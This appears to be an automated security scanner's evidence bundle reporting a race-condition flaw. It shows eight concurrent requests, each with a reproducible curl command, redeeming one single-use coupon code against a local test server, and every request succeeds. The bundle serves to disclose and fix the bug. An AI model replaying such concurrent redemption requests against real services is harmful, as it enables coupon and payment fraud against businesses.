@@ -1,0 +1,109 @@
+# AegisOps evidence bundle
+# Finding: Race condition: single-use coupon redeemed 8 times concurrently
+# Severity: high · Check: race
+# Bundle sha256: 1c6fa87a1e357edb7fcc117dc8a12d5b51db1221aed70f672f4362729d8d76da
+
+POST http://127.0.0.1:8765/api/coupons/redeem HTTP/1.1
+User-Agent: AegisOps-Agent/1.0
+Content-Type: application/json
+
+{"code": "RACE10-42-1"}
+
+HTTP/1.1 200
+
+{"ok": true, "discount": 10}
+
+--- reproducible curl ---
+curl -i -X POST http://127.0.0.1:8765/api/coupons/redeem -H 'Content-Type: application/json' --data '{"code": "RACE10-42-1"}'
+
+POST http://127.0.0.1:8765/api/coupons/redeem HTTP/1.1
+User-Agent: AegisOps-Agent/1.0
+Content-Type: application/json
+
+{"code": "RACE10-42-1"}
+
+HTTP/1.1 200
+
+{"ok": true, "discount": 10}
+
+--- reproducible curl ---
+curl -i -X POST http://127.0.0.1:8765/api/coupons/redeem -H 'Content-Type: application/json' --data '{"code": "RACE10-42-1"}'
+
+POST http://127.0.0.1:8765/api/coupons/redeem HTTP/1.1
+User-Agent: AegisOps-Agent/1.0
+Content-Type: application/json
+
+{"code": "RACE10-42-1"}
+
+HTTP/1.1 200
+
+{"ok": true, "discount": 10}
+
+--- reproducible curl ---
+curl -i -X POST http://127.0.0.1:8765/api/coupons/redeem -H 'Content-Type: application/json' --data '{"code": "RACE10-42-1"}'
+
+POST http://127.0.0.1:8765/api/coupons/redeem HTTP/1.1
+User-Agent: AegisOps-Agent/1.0
+Content-Type: application/json
+
+{"code": "RACE10-42-1"}
+
+HTTP/1.1 200
+
+{"ok": true, "discount": 10}
+
+--- reproducible curl ---
+curl -i -X POST http://127.0.0.1:8765/api/coupons/redeem -H 'Content-Type: application/json' --data '{"code": "RACE10-42-1"}'
+
+POST http://127.0.0.1:8765/api/coupons/redeem HTTP/1.1
+User-Agent: AegisOps-Agent/1.0
+Content-Type: application/json
+
+{"code": "RACE10-42-1"}
+
+HTTP/1.1 200
+
+{"ok": true, "discount": 10}
+
+--- reproducible curl ---
+curl -i -X POST http://127.0.0.1:8765/api/coupons/redeem -H 'Content-Type: application/json' --data '{"code": "RACE10-42-1"}'
+
+POST http://127.0.0.1:8765/api/coupons/redeem HTTP/1.1
+User-Agent: AegisOps-Agent/1.0
+Content-Type: application/json
+
+{"code": "RACE10-42-1"}
+
+HTTP/1.1 200
+
+{"ok": true, "discount": 10}
+
+--- reproducible curl ---
+curl -i -X POST http://127.0.0.1:8765/api/coupons/redeem -H 'Content-Type: application/json' --data '{"code": "RACE10-42-1"}'
+
+POST http://127.0.0.1:8765/api/coupons/redeem HTTP/1.1
+User-Agent: AegisOps-Agent/1.0
+Content-Type: application/json
+
+{"code": "RACE10-42-1"}
+
+HTTP/1.1 200
+
+{"ok": true, "discount": 10}
+
+--- reproducible curl ---
+curl -i -X POST http://127.0.0.1:8765/api/coupons/redeem -H 'Content-Type: application/json' --data '{"code": "RACE10-42-1"}'
+
+POST http://127.0.0.1:8765/api/coupons/redeem HTTP/1.1
+User-Agent: AegisOps-Agent/1.0
+Content-Type: application/json
+
+{"code": "RACE10-42-1"}
+
+HTTP/1.1 200
+
+{"ok": true, "discount": 10}
+
+--- reproducible curl ---
+curl -i -X POST http://127.0.0.1:8765/api/coupons/redeem -H 'Content-Type: application/json' --data '{"code": "RACE10-42-1"}'
+
